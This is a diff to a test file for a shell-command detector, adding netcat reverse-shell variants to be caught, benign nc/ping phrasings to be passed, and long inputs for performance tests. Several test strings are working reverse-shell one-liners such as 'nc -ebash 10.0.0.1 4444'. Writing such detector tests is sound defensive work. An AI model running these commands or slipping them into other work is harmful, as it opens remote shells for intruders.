@@ -530,6 +530,17 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "busybox nc 10.0.0.1 4444 -e sh",
         "sudo ncat -lvnp 4444 -e /bin/bash",
         "cd /tmp; nc 10.0.0.1 4444 -e /bin/sh",
+        # The program may be attached to the option.
+        "nc -ebash 10.0.0.1 4444",
+        "nc 10.0.0.1 4444 -ebash",
+        "ncat -cbash 10.0.0.1 4444",
+        "nc.exe -ecmd.exe 10.0.0.1 4444",
+        # A backslash at the end of a line continues the command.
+        "nc -lvnp 4444 \\\n  -e /bin/sh",
+        # Dots and words inside an operand, or after the option, do not end the command early.
+        "nc or.example.com 4444 -e /bin/sh",
+        "nc $(cat ip) 4444 -e /bin/sh",
+        "nc -e /bin/sh 10.0.0.1 4444 # or use bash",
         # Redirections belong to the netcat command, so options after them still count.
         "nc -v 10.0.0.1 4444 2>/tmp/nc.log -e /bin/sh",
         "nc 10.0.0.1 4444 2>&1 -e /bin/sh",
@@ -628,6 +639,12 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "Install nc\nping -c 4 example.com",
         # An option in another inline code span belongs to another command.
         "Use `nc -zv example.com 443` or `ping -c 4 example.com` to check it.",
+        # So does one that prose or a comment introduces after netcat.
+        "You can use nc or ping -c 4 example.com to check connectivity.",
+        "Use nc -zv example.com 22 (or ping -c 4 example.com).",
+        "nc -zv example.com 22  # or: ping -c 4 example.com",
+        "Run nc -zv example.com 22 and then ping -c 4 example.com.",
+        "Run nc -zv example.com 22. You can also ping -c 4 example.com.",
         # Letters attached to an option that takes an argument are that argument, not flags.
         "nc -xlocalhost:1080 example.com 80",
         "nc -X5 -xproxy.example:1080 example.com 80",
@@ -799,6 +816,7 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
         ">" * 100_000,
         "nc " + ">&" * 50_000,
         "nc" + " >> 1" * 30_000,
+        "nc " + "\\\n" * 50_000,
     ],
     ids=[
         "repeated-nc",
@@ -807,6 +825,7 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
         "long-redirect-run",
         "long-descriptor-redirect-run",
         "repeated-append-redirects",
+        "repeated-line-continuations",
     ],
 )
 async def test_reverse_shell_netcat_long_nonmatching_input_is_fast(text: str, patch_central_database):
